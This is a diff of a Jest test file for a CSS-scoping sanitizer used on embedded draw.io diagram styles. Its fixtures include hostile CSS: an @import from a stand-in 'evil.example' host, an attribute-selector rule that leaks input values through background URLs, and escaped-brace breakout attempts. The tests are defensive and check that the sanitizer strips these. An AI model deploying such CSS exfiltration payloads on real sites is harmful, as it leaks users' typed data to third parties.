@@ -7,47 +7,65 @@ const renameId = (id: string) => ids[id];
 describe('scopeCss', () => {
   it('prefixes every selector in a selector list', () => {
     expect(scopeCss('rect, .label text { fill: red; }', SCOPE, renameId)).toBe(
-      `${SCOPE} rect, ${SCOPE} .label text{ fill: red; }`
+      `${SCOPE} rect, ${SCOPE} .label text{fill: red;}`
     );
   });
 
   it('renames id selectors that were scoped and leaves unknown ids alone', () => {
     expect(scopeCss('#page > svg, #other { display: none; }', SCOPE, renameId)).toBe(
-      `${SCOPE} #s1-page > svg, ${SCOPE} #other{ display: none; }`
+      `${SCOPE} #s1-page > svg, ${SCOPE} #other{display: none;}`
     );
   });
 
   it('rewrites url(#id) references but not hex colors', () => {
     expect(scopeCss('g { filter: url("#glow"); color: #fff; }', SCOPE, renameId)).toBe(
-      `${SCOPE} g{ filter: url("#s1-glow"); color: #fff; }`
+      `${SCOPE} g{filter: url("#s1-glow"); color: #fff;}`
     );
   });
 
-  it('keeps keyframes and font-face rules intact', () => {
+  it('keeps keyframes and the draw.io light-dark @supports block', () => {
     const css =
-      '@keyframes ge-flow { to { stroke-dashoffset: 0; } } @font-face { font-family: X; src: url(data:font/woff2;base64,AA); }';
+      '@keyframes ge-flow { to { stroke-dashoffset: 0; } } @supports (color: light-dark(#000, #fff)) { text { color: light-dark(#000, #fff); } }';
     expect(scopeCss(css, SCOPE, renameId)).toBe(
-      '@keyframes ge-flow{ to { stroke-dashoffset: 0; } }\n@font-face{ font-family: X; src: url(data:font/woff2;base64,AA); }'
+      `@keyframes ge-flow{to{stroke-dashoffset: 0;}}\n@supports (color: light-dark(#000, #fff)){${SCOPE} text{color: light-dark(#000, #fff);}}`
     );
   });
 
-  it('scopes rules nested in @media and @supports', () => {
+  it('scopes rules nested in @media', () => {
     expect(scopeCss('@media (prefers-color-scheme: dark) { text { fill: white; } }', SCOPE, renameId)).toBe(
-      `@media (prefers-color-scheme: dark){${SCOPE} text{ fill: white; }}`
+      `@media (prefers-color-scheme: dark){${SCOPE} text{fill: white;}}`
     );
   });
 
-  it('drops @import and unknown at-rules so diagrams cannot load or restyle page-level content', () => {
-    expect(
-      scopeCss('@import url(https://evil.example/x.css); @page { margin: 0 } body { display: none }', SCOPE, renameId)
-    ).toBe(`${SCOPE} body{ display: none }`);
+  it('drops @import, @font-face and other at-rules that reach past the diagram', () => {
+    const css =
+      '@import url(https://evil.example/x.css); @font-face { font-family: Inter; src: url(data:font/woff2;base64,AA); } @page { margin: 0 } body { display: none }';
+    expect(scopeCss(css, SCOPE, renameId)).toBe(`${SCOPE} body{display: none;}`);
   });
 
-  it('does not split on braces or commas inside strings', () => {
-    expect(scopeCss('text[data-x="a,{b}"] { content: "}"; }', SCOPE, renameId)).toBe(
-      `${SCOPE} text[data-x="a,{b}"]{ content: "}"; }`
+  it('drops declarations that load external URLs and keeps fragment and data URLs', () => {
+    const css =
+      'input[value^="a"] { background: url(https://evil.example/a); fill: url(#glow); } image { mask: url("data:image/png;base64,AA"); cursor: image-set("https://evil.example/c.png" 1x); }';
+    expect(scopeCss(css, SCOPE, renameId)).toBe(
+      `${SCOPE} input[value^="a"]{fill: url(#s1-glow);}\n${SCOPE} image{mask: url("data:image/png;base64,AA");}`
     );
   });
+
+  it('does not split on commas inside attribute selector strings', () => {
+    expect(scopeCss('text[data-x="a,{b}"] { fill: red; }', SCOPE, renameId)).toBe(
+      `${SCOPE} text[data-x="a,{b}"]{fill: red;}`
+    );
+  });
+
+  // Escapes depend on the browser's parser; jsdom rejects them, so these only check that nothing
+  // unscoped comes out. The Playwright test checks the same inputs in a real browser.
+  it.each([['a{color:red\\}} body{display:none}'], ['a\\{}{color:red} body{display:none}']])(
+    'never emits unscoped rules for escaped braces: %s',
+    (css) => {
+      jest.spyOn(console, 'error').mockImplementation(() => {});
+      expect(scopeCss(css, SCOPE, renameId)).not.toMatch(/(^|\})\s*body/);
+    }
+  );
 });
 
 describe('rewriteUrlRefs', () => {
